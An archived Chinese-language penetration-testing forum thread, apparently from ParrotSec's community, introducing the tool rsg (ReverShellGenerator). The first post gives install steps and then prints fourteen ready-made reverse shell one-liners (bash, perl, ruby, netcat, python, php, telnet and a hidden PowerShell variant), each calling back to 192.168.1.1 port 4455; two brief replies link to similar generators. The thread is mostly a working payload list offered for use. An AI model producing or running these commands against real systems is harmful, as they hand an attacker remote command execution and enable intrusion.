@@ -1,0 +1,98 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>ReverShellGenerator:一行命令得到14种一句话反弹shell · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>ReverShellGenerator:一行命令得到14种一句话反弹shell</h1>
+<div class="summary">2017-12-26　·　2 条回复　·　5,731 次浏览　权限维持</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2017-12-26 15:16</time><a href="#p1" class="number">#1</a></div><div class="text"><h2>一款生成各种反向shell的工具:<a href="https://github.com/mthbernardes/rsg" rel="noopener noreferrer nofollow ugc">ReverShellGenerator</a>
+</h2>
+<p>###下载</p>
+<pre><code>git clone https://github.com/mthbernardes/rsg.git
+
+</code></pre>
+<p>###安装</p>
+<pre><code>cd rsg/
+sudo chmod +x install.sh 
+</code></pre>
+<pre><code>┌─[✗]─[parrot@parrot]─[~/Desktop/rsg]
+└──╼ $sudo ./install.sh 
+Collecting clint (from -r dependencies.txt (line 1))
+  Downloading clint-0.5.1.tar.gz
+Collecting args (from clint-&gt;-r dependencies.txt (line 1))
+  Downloading args-0.1.0.tar.gz
+Building wheels for collected packages: clint, args
+  Running setup.py bdist_wheel for clint ... done
+  Stored in directory: /root/.cache/pip/wheels/aa/65/4a/a0bceb0a6bee518b1dace4c803f24c4ac8febe55bdca0f14ed
+  Running setup.py bdist_wheel for args ... done
+  Stored in directory: /root/.cache/pip/wheels/0a/e0/66/35419f9f9ee41099a3631f0f308b9604bd1ffeabc066d69070
+Successfully built clint args
+Installing collected packages: args, clint
+Successfully installed args-0.1.0 clint-0.5.1
+Syntax Error:
+python /usr/local/bin/rsg ip port
+Example:
+python /usr/local/bin/rsg 192.168.10.1 4444
+
+</code></pre>
+<p>##使用</p>
+<p>使用方法非常简单</p>
+<p>执行</p>
+<pre><code>rsg [回连的ip] [回连的端口]
+</code></pre>
+<p>之后会得到各种反弹一句话，包括Linux和Windows</p>
+<p>如:</p>
+<pre><code>┌─[✗]─[parrot@parrot]─[~/Desktop/rsg]
+└──╼ $rsg 192.168.1.1 4455
+BASH REVERSE SHELL
+bash -i &gt;&amp; /dev/tcp/192.168.1.1/4455 0&gt;&amp;1
+
+BASH REVERSE SHELL
+0&lt;&amp;196;exec 196&lt;&gt;/dev/tcp/192.168.1.1/4455; sh &lt;&amp;196 &gt;&amp;196 2&gt;&amp;196
+
+PERL REVERSE SHELL
+perl -MIO -e '$p=fork;exit,if($p);$c=new IO::Socket::INET(PeerAddr,"192.168.1.1:4455");STDIN-&gt;fdopen($c,r);$~-&gt;fdopen($c,w);system$_ while&lt;&gt;;'
+
+PERL REVERSE SHELL WINDOWS
+perl -MIO -e '$c=new IO::Socket::INET(PeerAddr,"192.168.1.1:4455");STDIN-&gt;fdopen($c,r);$~-&gt;fdopen($c,w);system$_ while&lt;&gt;;'
+
+RUBY REVERSE SHELL
+ruby -rsocket -e 'exit if fork;c=TCPSocket.new("192.168.1.1","4455");while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'
+
+RUBY REVERSE SHELL
+ruby -rsocket -e'f=TCPSocket.open("192.168.1.1",4455).to_i;exec sprintf("/bin/sh -i &lt;&amp;%d &gt;&amp;%d 2&gt;&amp;%d",f,f,f)'
+
+RUBY REVERSE SHELL WINDOWS
+ruby -rsocket -e 'c=TCPSocket.new("192.168.1.1","4455");while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'
+
+NETCAT REVERSE SHELL
+nc -c /bin/sh 192.168.1.1 4455
+
+NETCAT REVERSE SHELL
+/bin/sh | nc 192.168.1.1 4455
+
+NETCAT REVERSE SHELL
+rm -f /tmp/p; mknod /tmp/p p &amp;&amp; nc 192.168.1.1 4455 0/tmp/p
+
+PYTHON REVERSE SHELL
+python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("192.168.1.1",4455));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+
+PHP REVERSE SHELL
+php -r '$sock=fsockopen("192.168.1.1",4455);exec("/bin/sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3");'
+
+TELNET REVERSE SHELL
+rm -f /tmp/p; mknod /tmp/p p &amp;&amp; telnet 192.168.1.1 4455 0/tmp/p
+
+POWERSHELL REVERSE SHELL
+powershell -NoP -NonI -W Hidden -Exec Bypass -Command New-Object System.Net.Sockets.TCPClient("192.168.1.1",4455);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2&gt;&amp;1 | Out-String );$sendback2  = $sendback + "PS " + (pwd).Path + "&gt; ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
+
+Select your payload, press any key to start the nc listener and send it to the target...
+</code></pre>
+<p>之后输入任意键会启动nc进行监听等待回连</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>1</span></div></article><article id="p2" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2017-12-26 15:24</time><a href="#p2" class="number">#2</a></div><div class="text"><p>还有篇类似的文章:</p>
+<p><a class="" href="http://www.52bug.cn/%E9%BB%91%E5%AE%A2%E6%8A%80%E6%9C%AF/3962.html" rel="noopener noreferrer nofollow ugc">http://www.52bug.cn/黑客技术/3962.html</a></p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p3" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2020-04-13 20:32</time><a href="#p3" class="number">#3</a></div><div class="text"><p>搞了个在线的 <a href="https://ares-x.com/tools/reverse-shell/" rel="noopener noreferrer nofollow ugc">https://ares-x.com/tools/reverse-shell/</a></p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
